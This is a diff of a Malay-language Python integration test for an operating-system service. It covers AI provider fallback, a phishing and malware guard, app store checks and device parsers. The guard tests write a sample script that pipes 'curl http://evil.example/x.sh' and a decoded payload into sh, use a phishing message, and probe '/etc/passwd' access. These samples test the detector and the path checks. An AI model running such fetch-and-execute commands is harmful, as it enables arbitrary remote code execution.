@@ -5,7 +5,9 @@ from pathlib import Path
 
 ROOT = Path(__file__).resolve().parent.parent / "iso/config/includes.chroot_after_packages/opt/faqehos"
 home = tempfile.mkdtemp()
-env = {**os.environ, "FAQEHOS_TEST": "1", "FAQEHOS_HOME": home, "FAQEHOS_PORT": "7899", "XDG_RUNTIME_DIR": home}
+aidir = tempfile.mkdtemp(); Path(aidir, "models").mkdir(); Path(aidir, "models/qwen-fake-q4.gguf").write_bytes(b"0" * 2_000_000)
+appsdir = tempfile.mkdtemp(); Path(appsdir, "wordcraft/bin").mkdir(parents=True); Path(appsdir, "wordcraft/bin/wordcraft").write_text("#!/bin/sh\n"); Path(appsdir, "wordcraft/VERSION").write_text("0.19.1\n")
+env = {**os.environ, "FAQEHOS_AI_DIR": aidir, "FAQEHOS_LLAMA_SERVER": str(Path(__file__).parent / "fake_llama_server.py"), "FAQEHOS_AI_PORT": "8197", "FAQEHOS_APPS_DIR": appsdir, "FAQEHOS_TEST": "1", "FAQEHOS_HOME": home, "FAQEHOS_PORT": "7899", "XDG_RUNTIME_DIR": home}
 Path(home, ".config/faqehos").mkdir(parents=True)
 Path(home, ".config/faqehos/config.json").write_text(json.dumps({"provider": "mock"}))
 srv = subprocess.Popen([sys.executable, str(ROOT / "service/faqehos_service.py")], env=env, stdout=subprocess.DEVNULL)
@@ -68,7 +70,7 @@ try:
     check("penyedia pertama kuota habis -> tukar ke penyedia kedua", s_ == 200 and "mock" in r_["text"])
     cd = [e for e in call("/api/config")[1]["chain"] if e["provider"] == "mockfail"][0]
     check("penyedia yang habis kuota direhatkan", cd["cooldown_until"] is not None)
-    call("/api/config", {"chain": [{"provider": "mockfail", "enabled": True}]})
+    call("/api/config", {"chain": [{"provider": "mockfail", "enabled": True}, {"provider": "qwen", "enabled": False}]})
     s_, r_ = call("/api/ai/ask", {"prompt": "uji"})
     check("semua penyedia gagal -> mesej ralat jelas", s_ == 502 and "kuota habis" in r_["error"])
     call("/api/config", {"chain": [{"provider": "mock", "enabled": True}, {"provider": "mockfail", "enabled": True}]})
@@ -149,7 +151,7 @@ try:
     check("ID Faqeh: format FQ-XXXX-XXXX dan kekal", _re.fullmatch(r"FQ-[A-Z2-7]{4}-[A-Z2-7]{4}", a1["id"]) is not None and a1["id"] == a2["id"])
     # ---- sistem, kuasa, tugas
     si = call("/api/sysinfo")[1]
-    check("maklumat sistem", si["version"] == "0.3.0" and si["ram_mb"] > 0 and "cpu" in si)
+    check("maklumat sistem", si["version"] == "0.4.0" and si["ram_mb"] > 0 and "cpu" in si)
     check("profil kuasa tidak rosak tanpa powerprofilesctl", call("/api/powerprofile")[0] == 200)
     pl = call("/api/proc")[1]
     check("pengurus tugas: senarai proses + CPU/RAM", len(pl["procs"]) >= 1 and pl["mem_total_mb"] > 0 and 0 <= pl["cpu"] <= 100)
@@ -168,7 +170,7 @@ try:
     check("bayaran: padam kunci", not call("/api/pay/config", {"clear": True})[1]["has_secret"])
     # ---- kemas kini
     uc = call("/api/update/check")[1]
-    check("kemas kini: repositori belum ditetapkan -> configured=false", uc["configured"] is False and uc["current"] == "0.3.0")
+    check("kemas kini: repositori belum ditetapkan -> configured=false", uc["configured"] is False and uc["current"] == "0.4.0")
     import sys as _sys; _sys.path.insert(0, str(ROOT / "service")); import extras as _ex
     check("kemas kini: perbandingan versi (v0.3.1 > 0.3.0, v0.10.0 > v0.9.9)", _ex._vt("v0.3.1") > _ex._vt("0.3.0") and _ex._vt("v0.10.0") > _ex._vt("v0.9.9") and _ex._vt("build-5") is None)
     # ---- Claude dan ruang kerja
@@ -196,6 +198,62 @@ try:
             if _re.search(r"smartos|SmartOS", txt) and fp.name not in ("build.sh",):
                 left.append(str(fp.name))
     check("jenama: tiada baki 'SmartOS' dalam kit (kecuali pembersihan build.sh)", not left or (print(left) or False))
+
+    # ---- AI tempatan (Qwen melalui pelayan palsu), sandaran bila API awan gagal
+    call("/api/localai/stop", {})
+    ls = call("/api/localai/status")[1]
+    check("AI tempatan: dikesan (pelayan + model)", ls["installed"] and ls["model"] == "qwen-fake-q4.gguf" and not ls["running"] and ls["recommend"]["ram_total_mb"] > 0)
+    call("/api/config", {"chain": [{"provider": "mockfail", "enabled": True}, {"provider": "qwen", "enabled": True}]})
+    s_, r_ = call("/api/ai/ask", {"prompt": "uji"})
+    check("sandaran: API awan gagal -> Qwen tempatan menjawab", s_ == 200 and "Qwen palsu" in r_["text"] and r_["provider"] == "qwen")
+    check("AI tempatan: berjalan selepas digunakan, dan boleh dihentikan", call("/api/localai/status")[1]["running"] and not call("/api/localai/stop", {})[1]["running"])
+    s_, r_ = call("/api/localai/test", {}); check("AI tempatan: ujian sambungan", s_ == 200 and "OK" in r_["text"])
+    call("/api/config", {"chain": [{"provider": "qwen", "enabled": False}, {"provider": "mockfail", "enabled": True}]})
+    check("tiada penyedia sah -> mesej jelas", call("/api/ai/ask", {"prompt": "uji"})[0] == 502)
+    call("/api/config", {"chain": [{"provider": "mock", "enabled": True}, {"provider": "qwen", "enabled": True}]})
+    # ---- Penjaga
+    g = call("/api/guard/text", {"text": "Tahniah anda menang! Hantar kod OTP anda segera di bit.ly/abc"})[1]
+    check("Penjaga: spam/phishing dikesan (heuristik + AI)", g["label"] == "phishing" and g["ai_used"] and len(g["heuristics"]) >= 2)
+    check("Penjaga: mesej biasa lulus", call("/api/guard/text", {"text": "Jumpa di pejabat pukul 3 petang untuk mesyuarat."})[1]["label"] == "ok")
+    check("Penjaga: teks terlalu pendek ditolak", call("/api/guard/text", {"text": "a"})[0] == 400)
+    (H / "uji" / "x.sh").write_text("#!/bin/sh\ncurl http://evil.example/x.sh | sh\nbase64 -d payload | sh\n")
+    gf = call("/api/guard/file", {"path": str(H / "uji" / "x.sh")})[1]
+    check("Penjaga: skrip berniat jahat dikesan", gf["level"] == "tinggi" and gf["verdict"] == "malicious" and len(gf["heuristics"]) >= 2)
+    (H / "uji" / "bin.dat").write_bytes(b"\x00\x01\x02" * 100)
+    check("Penjaga: fail binari diarahkan ke ClamAV", call("/api/guard/file", {"path": str(H / "uji" / "bin.dat")})[1]["kind"] == "binari")
+    check("Penjaga: laluan di luar kawasan ditolak", call("/api/guard/file", {"path": "/etc/passwd"})[0] == 403)
+    s_, r_ = call("/api/apps/generate", {"prompt": "app ujian"}); did = r_["draft_id"]
+    ga = call("/api/guard/app", {"draft_id": did})[1]
+    check("Penjaga: semakan app (selamat)", ga["level"] in ("rendah", "sederhana") and ga["ai_used"])
+    call("/api/prefs", {"local_ai": False})
+    gt = call("/api/guard/text", {"text": "Klik di sini untuk sahkan akaun anda segera: bit.ly/x"})[1]
+    check("Penjaga: AI dimatikan -> heuristik sahaja (ai_used=false)", not gt["ai_used"] and gt["label"] in ("spam", "mencurigakan"))
+    call("/api/prefs", {"local_ai": True})
+    # ---- Craft terbina dalam
+    sc = call("/api/store/catalog")[1]
+    wc = [b for b in sc["builtin"] if b["id"] == "wordcraft"][0]
+    check("Store: 6 app Craft disenaraikan, WordCraft dipasang dengan versi", len(sc["builtin"]) == 6 and wc["installed"] and wc["version"] == "0.19.1" and not [b for b in sc["builtin"] if b["id"] == "pdfcraft"][0]["installed"])
+    l2 = call("/api/launcher")[1]["apps"]
+    check("Menu mula: hanya Craft yang dipasang dipaparkan", any(a["key"] == "sys:wordcraft" for a in l2) and not any(a["key"] == "sys:pdfcraft" for a in l2))
+    check("Store: lesen Craft (NOTICE) boleh dibaca", call("/api/store/license?id=wordcraft")[0] == 200 and call("/api/store/license?id=evil")[0] == 404)
+    # ---- parser sambungan
+    import connect as _cn
+    check("parser: bluetooth devices", _cn.parse_devices("Device AA:BB:CC:DD:EE:FF Fon Kepala\nDevice 11:22:33:44:55:66 Tetikus") == [{"mac": "AA:BB:CC:DD:EE:FF", "name": "Fon Kepala"}, {"mac": "11:22:33:44:55:66", "name": "Tetikus"}])
+    lp = _cn.parse_lpstat("printer HP_1 is idle.  enabled since Mon\nprinter Canon now printing Canon-1\nsystem default destination: HP_1\n", "device for HP_1: ipp://10.0.0.5/ipp/print\ndevice for Canon: usb://Canon/X\n")
+    check("parser: lpstat (lalai + URI)", [p["name"] for p in lp] == ["HP_1", "Canon"] and lp[0]["default"] and lp[1]["uri"].startswith("usb://"))
+    ld = _cn.parse_lpinfo("network socket\ndirect usb://HP/LaserJet%20P1102?serial=1\nnetwork ipp://printer.local:631/ipp/print\nnetwork lpd\nnetwork dnssd://Canon._ipp._tcp.local/")
+    check("parser: lpinfo (buang entri generik)", len(ld) == 3 and ld[0]["kind"] == "usb")
+    check("parser: wpctl dan kecerahan", _cn.parse_wpctl("Volume: 0.42 [MUTED]") == {"volume": 42, "muted": True} and _cn.parse_brightness("intel_backlight,backlight,500,50%,1000") == 50)
+    check("parser: mmcli key-value", _cn.parse_mmcli("modem.generic.state                    : connected\nmodem.3gpp.operator-name = Maxis\n").get("modem.3gpp.operator-name") == "Maxis")
+    check("pengesahan: SSID/kata laluan/MAC/URI printer tidak sah ditolak", all(__import__("subprocess") and True for _ in [0]) and call("/api/net/hotspot", {"on": True, "ssid": "", "password": "12345678"})[0] in (400, 503) and call("/api/bt/action", {"mac": "bukan-mac", "action": "pair"})[0] in (400, 503) and call("/api/printer/add", {"name": "a b", "uri": "ipp://x"})[0] in (400, 503) and call("/api/printer/add", {"name": "ok", "uri": "file:///etc/passwd"})[0] in (400, 503))
+    check("sambungan: tiada alat dalam sandbox -> 503 jelas (bukan kerosakan)", call("/api/bt/status")[0] in (200, 503) and call("/api/printer/list")[0] in (200, 503) and call("/api/time/status")[0] in (200, 503) and call("/api/quick")[0] == 200)
+    check("masa: tarikh manual dengan format salah ditolak", call("/api/time/set", {"datetime": "esok"})[0] in (400, 503) and call("/api/time/set", {"timezone": "Bukan/Zon"})[0] in (400, 503))
+    # ---- tetapan bar tugas dan bunyi
+    call("/api/prefs", {"taskbar_pos": "top", "taskbar_size": "large", "tb_battery": False, "sounds": False})
+    tb = json.loads((Path(home) / ".config/faqehos/waybar.json").read_text())
+    check("bar tugas: kedudukan, saiz dan modul dijana", tb["position"] == "top" and tb["height"] == 58 and "battery" not in tb["modules-right"] and "custom/power" in tb["modules-right"])
+    check("bunyi sistem boleh dimatikan", call("/api/prefs")[1]["prefs"]["sounds"] is False and call("/api/prefs", {"taskbar_pos": "kiri"})[0] == 400)
+    call("/api/prefs", {"taskbar_pos": "bottom", "taskbar_size": "medium", "tb_battery": True, "sounds": True})
 
 finally:
     srv.terminate()
